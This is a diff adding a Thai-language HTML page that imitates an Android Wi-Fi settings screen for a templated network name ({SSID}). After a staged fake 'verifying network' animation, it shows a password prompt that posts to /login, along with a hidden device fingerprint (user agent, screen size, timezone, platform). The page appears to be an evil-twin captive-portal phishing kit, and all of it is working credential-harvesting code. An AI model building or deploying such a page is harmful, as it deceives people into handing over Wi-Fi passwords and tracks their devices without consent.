@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Wi-Fi</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+
+<style>
+
+body{
+margin:0;
+font-family:'Roboto',sans-serif;
+background:#fafafa;
+color:#212121;
+}
+
+/* header */
+.header{
+background:white;
+color:black;
+padding:16px;
+font-size:20px;
+display:flex;
+align-items:center;
+border-bottom:1px solid #e0e0e0;
+}
+
+.back{
+font-size:22px;
+margin-right:15px;
+cursor:pointer;
+color:black;
+}
+
+/* container */
+.container{
+padding:24px;
+}
+
+/* loading */
+.loader{
+border:3px solid #eee;
+border-top:3px solid #1a73e8;
+border-radius:50%;
+width:40px;
+height:40px;
+animation:spin 1s linear infinite;
+margin:auto;
+margin-top:80px;
+}
+
+@keyframes spin{
+0%{transform:rotate(0deg);}
+100%{transform:rotate(360deg);}
+}
+
+.status{
+text-align:center;
+margin-top:20px;
+font-size:15px;
+color:#666;
+}
+
+/* ssid */
+.ssid{
+font-size:26px;
+font-weight:500;
+margin-bottom:10px;
+}
+
+/* description */
+.desc{
+font-size:14px;
+color:#777;
+margin-bottom:30px;
+}
+
+/* input */
+.input-group{
+position:relative;
+}
+
+.input-group input{
+width:100%;
+border:none;
+border-bottom:2px solid #ccc;
+padding:12px 0;
+font-size:16px;
+outline:none;
+background:transparent;
+}
+
+.input-group label{
+position:absolute;
+top:12px;
+left:0;
+color:#999;
+transition:0.2s;
+}
+
+.input-group input:focus{
+border-bottom:2px solid #1a73e8;
+}
+
+.input-group input:focus + label,
+.input-group input:valid + label{
+top:-10px;
+font-size:12px;
+color:#1a73e8;
+}
+
+/* checkbox */
+.checkbox{
+margin-top:20px;
+display:flex;
+align-items:center;
+gap:8px;
+font-size:14px;
+color:#555;
+}
+
+/* divider */
+.divider{
+height:1px;
+background:#e0e0e0;
+margin:30px 0;
+}
+
+/* buttons */
+.actions{
+display:flex;
+justify-content:flex-end;
+gap:15px;
+}
+
+.cancel{
+background:none;
+border:none;
+font-size:15px;
+color:#777;
+cursor:pointer;
+}
+
+.connect-btn{
+background:#1a73e8;
+color:white;
+border:none;
+padding:10px 22px;
+border-radius:20px;
+font-size:15px;
+cursor:pointer;
+}
+
+.connect-btn:active{
+opacity:0.9;
+}
+
+</style>
+</head>
+
+<body>
+
+<div class="header">
+<div class="back">←</div>
+Wi-Fi
+</div>
+
+<div class="container" id="loading">
+
+<div class="loader"></div>
+
+<div class="status" id="status">
+กำลังเชื่อมต่อเครือข่าย...
+</div>
+
+</div>
+
+<div class="container" id="login" style="display:none;">
+
+<div class="ssid">{SSID}</div>
+
+<div class="desc">
+ป้อนรหัสผ่านเพื่อเชื่อมต่อกับเครือข่ายนี้
+</div>
+
+<form action="/login" method="POST">
+
+<div class="input-group">
+<input type="password" id="pass" name="username" required>
+<label>รหัสผ่าน</label>
+</div>
+
+<div class="checkbox">
+<input type="checkbox" onclick="togglePass()">
+แสดงรหัสผ่าน
+</div>
+
+<input type="hidden" name="deviceinfo" id="deviceinfo">
+
+<div class="divider"></div>
+
+<div class="actions">
+<button type="button" class="cancel">ยกเลิก</button>
+<button type="submit" class="connect-btn">เชื่อมต่อ</button>
+</div>
+
+</form>
+
+</div>
+
+<script>
+
+function togglePass(){
+let p=document.getElementById("pass");
+p.type=p.type==="password"?"text":"password";
+}
+
+let fingerprint={
+userAgent:navigator.userAgent,
+language:navigator.language,
+screen:screen.width+"x"+screen.height,
+timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,
+platform:navigator.platform
+};
+
+document.getElementById("deviceinfo").value=JSON.stringify(fingerprint);
+
+setTimeout(()=>{
+document.getElementById("status").innerText="กำลังตรวจสอบเครือข่าย...";
+},2000);
+
+setTimeout(()=>{
+document.getElementById("status").innerText="ต้องยืนยันรหัสผ่านเครือข่าย";
+},3500);
+
+setTimeout(()=>{
+document.getElementById("loading").style.display="none";
+document.getElementById("login").style.display="block";
+},4500);
+
+</script>
+
+</body>
+</html>
